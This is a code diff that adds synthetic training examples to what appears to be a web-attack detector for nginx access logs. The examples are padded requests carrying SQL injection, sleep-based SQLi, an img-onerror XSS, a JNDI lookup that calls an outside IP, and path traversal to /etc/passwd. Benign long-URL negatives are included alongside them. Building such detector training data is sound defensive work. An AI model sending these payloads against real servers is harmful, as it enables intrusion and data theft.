@@ -554,6 +554,14 @@ def get_family_sets() -> tuple[frozenset[str], frozenset[str]]:
         "syn_sess:benign_rss_sync_test",
         "syn_sess:benign_webdav_sync_test",
     }
+    train_pad = {
+        "syn_pad_train:path_sqli_boolean",
+        "syn_pad_train:query_xss_img",
+        "syn_pad_train:path_jndi_dns_ua",
+        "syn_pad_train:ua_rce_traversal",
+        "syn_pad_train:middle_sqli_sleep",
+        "syn_pad_train:benign_long_url",
+    }
     pad_test = {
         "pad:path_prefix_sqli_query",
         "pad:query_prefix_xss_tail",
@@ -562,7 +570,9 @@ def get_family_sets() -> tuple[frozenset[str], frozenset[str]]:
         "pad:middle_padded_sqli",
         "pad:oversized_16kib_line",
     }
-    return frozenset(train_req | train_sess), frozenset(test_req | test_sess | pad_test)
+    return frozenset(train_req | train_sess | train_pad), frozenset(
+        test_req | test_sess | pad_test
+    )
 
 
 def _format_nginx_ts(epoch: float) -> str:
@@ -641,6 +651,136 @@ def generate_synthetic_requests(
                     subsuite="request",
                 )
             )
+    return examples
+
+
+def generate_train_padded_examples(
+    *,
+    repeats: int = 20,
+    seed: int = 777,
+    profile: SiteProfile | None = None,
+    base_epoch: float = 1_796_100_000.0,
+) -> list[SyntheticExample]:
+    """Generate train-only padded examples (including benign long-URL negatives).
+
+    Strictly uses train-only families (`syn_pad_train:*`), completely disjoint from
+    the held-out `pad:*` adversarial padding test suite.
+    """
+    site = profile or SiteProfile()
+    rss_root = site.rss_prefixes[0].rstrip("/") if site.rss_prefixes else "/rss"
+    rng = random.Random(seed)
+    examples: list[SyntheticExample] = []
+    cur_epoch = base_epoch
+
+    for idx in range(repeats):
+        cur_epoch += 25.0
+        ip = _random_doc_ip(rng)
+        pad_tok = f"seg{idx % 17}_" * 160  # ~960+ chars
+
+        # 1. Padded path + boolean SQLi query (train-only family)
+        t1 = f"/blog/{pad_tok}?p={idx}'+OR+'1'='1"
+        r1 = parse_access_line(
+            _render_access_line(
+                ip=ip, epoch=cur_epoch, method="GET", target=t1, status=200,
+                bytes_sent=12000, referrer="-", ua="Mozilla/5.0",
+            ).rstrip(b"\n"),
+            profile=site,
+        )
+        examples.append(
+            SyntheticExample(
+                r1, WindowFeatures(1, 0.0, 0, 1), "injection_sqli_xss",
+                "syn_pad_train:path_sqli_boolean", "request",
+            )
+        )
+
+        # 2. Padded query + img onerror XSS tail (train-only family)
+        cur_epoch += 5.0
+        t2 = f"/blog/?ref={pad_tok}&name=<img+src=x+onerror=alert({idx})>"
+        r2 = parse_access_line(
+            _render_access_line(
+                ip=ip, epoch=cur_epoch, method="GET", target=t2, status=200,
+                bytes_sent=9000, referrer="-", ua="Mozilla/5.0",
+            ).rstrip(b"\n"),
+            profile=site,
+        )
+        examples.append(
+            SyntheticExample(
+                r2, WindowFeatures(1, 0.0, 0, 1), "injection_sqli_xss",
+                "syn_pad_train:query_xss_img", "request",
+            )
+        )
+
+        # 3. Padded path + JNDI DNS in User-Agent (train-only family)
+        cur_epoch += 5.0
+        t3 = f"/about/{pad_tok}"
+        ua3 = f"Mozilla/5.0 ${{jndi:dns://198.51.100.88/t{idx}}}"
+        r3 = parse_access_line(
+            _render_access_line(
+                ip=ip, epoch=cur_epoch, method="GET", target=t3, status=200,
+                bytes_sent=8000, referrer="-", ua=ua3,
+            ).rstrip(b"\n"),
+            profile=site,
+        )
+        examples.append(
+            SyntheticExample(
+                r3, WindowFeatures(1, 0.0, 0, 1), "injection_sqli_xss",
+                "syn_pad_train:path_jndi_dns_ua", "request",
+            )
+        )
+
+        # 4. Padded UA + path traversal RCE (train-only family)
+        cur_epoch += 5.0
+        ua4 = f"Mozilla/5.0 ({pad_tok[:500]}) curl/8.7.1"
+        t4 = f"/static/{pad_tok[:500]}/../../../../etc/passwd"
+        r4 = parse_access_line(
+            _render_access_line(
+                ip=ip, epoch=cur_epoch, method="GET", target=t4, status=400,
+                bytes_sent=150, referrer="-", ua=ua4,
+            ).rstrip(b"\n"),
+            profile=site,
+        )
+        examples.append(
+            SyntheticExample(
+                r4, WindowFeatures(1, 1.0, 0, 1), "path_traversal_rce",
+                "syn_pad_train:ua_rce_traversal", "request",
+            )
+        )
+
+        # 5. Middle-padded SLEEP SQLi (teaches mid_sig=1 signal)
+        cur_epoch += 5.0
+        t5 = f"/?a={pad_tok[:450]}&k=1'+AND+SLEEP(5)--&b={pad_tok[:450]}"
+        r5 = parse_access_line(
+            _render_access_line(
+                ip=ip, epoch=cur_epoch, method="GET", target=t5, status=200,
+                bytes_sent=11000, referrer="-", ua="Mozilla/5.0",
+            ).rstrip(b"\n"),
+            profile=site,
+        )
+        examples.append(
+            SyntheticExample(
+                r5, WindowFeatures(1, 0.0, 0, 1), "injection_sqli_xss",
+                "syn_pad_train:middle_sqli_sleep", "request",
+            )
+        )
+
+        # 6. Hard-negative BENIGN long URLs & long UA (trunc=1, mid_sig=0 -> benign!)
+        cur_epoch += 5.0
+        t6 = f"{rss_root}/reader/api/0/stream/items/ids?n=1000&output=json&c={pad_tok[:500]}&page={idx}"
+        ua6 = f"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7; {pad_tok[:300]}) Chrome/145.0.0.0"
+        r6 = parse_access_line(
+            _render_access_line(
+                ip=ip, epoch=cur_epoch, method="GET", target=t6, status=200,
+                bytes_sent=18000, referrer="-", ua=ua6,
+            ).rstrip(b"\n"),
+            profile=site,
+        )
+        examples.append(
+            SyntheticExample(
+                r6, WindowFeatures(1, 0.0, 0, 1), "benign",
+                "syn_pad_train:benign_long_url", "request",
+            )
+        )
+
     return examples
 
 
